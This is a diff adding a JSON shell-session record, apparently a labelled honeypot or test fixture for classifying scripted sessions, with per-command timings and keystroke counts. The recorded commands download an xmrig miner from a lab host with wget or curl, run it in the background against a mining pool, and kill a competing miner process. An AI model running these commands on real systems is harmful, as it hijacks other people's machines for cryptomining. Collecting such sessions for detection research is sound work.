@@ -1,0 +1,83 @@
+{
+ "session_id": "1795726452-testuser-12791",
+ "user": "testuser",
+ "src_ip": "192.168.56.20",
+ "src_port": 53468,
+ "started_epoch": 1795726452.0548563,
+ "mode": "pty",
+ "commands": [
+  {
+   "index": 0,
+   "text": "uname -a; nproc",
+   "t_start": 1.6972749999999999,
+   "t_enter": 1.6972749999999999,
+   "output_end": 1.704346,
+   "keystrokes": 16,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ps aux | grep -i [m]iner",
+   "t_start": 2.693953,
+   "t_enter": 2.693953,
+   "output_end": 2.703337,
+   "keystrokes": 25,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "cd /tmp || cd /var/tmp",
+   "t_start": 3.5822719999999997,
+   "t_enter": 3.5822719999999997,
+   "output_end": 3.582524,
+   "keystrokes": 23,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "wget -q -T 3 http://192.168.56.20:8000/xmrig -O .x || curl -s -m 3 http://192.168.56.20:8000/xmrig -o .x",
+   "t_start": 4.583107999999999,
+   "t_enter": 4.583107999999999,
+   "output_end": 4.592357999999999,
+   "keystrokes": 105,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "chmod +x .x",
+   "t_start": 5.769656999999999,
+   "t_enter": 5.769656999999999,
+   "output_end": 5.773319999999998,
+   "keystrokes": 12,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "./.x -o 192.168.56.20:3333 --donate-level 1 -B || true",
+   "t_start": 7.281642999999998,
+   "t_enter": 7.281642999999998,
+   "output_end": 7.282703999999998,
+   "keystrokes": 55,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "pkill -f kdevtmpfsi || true",
+   "t_start": 8.270187999999997,
+   "t_enter": 8.270187999999997,
+   "output_end": 8.277465999999997,
+   "keystrokes": 28,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "exit",
+   "t_start": 9.639851999999998,
+   "t_enter": 9.639851999999998,
+   "output_end": 9.640356999999998,
+   "keystrokes": 5,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
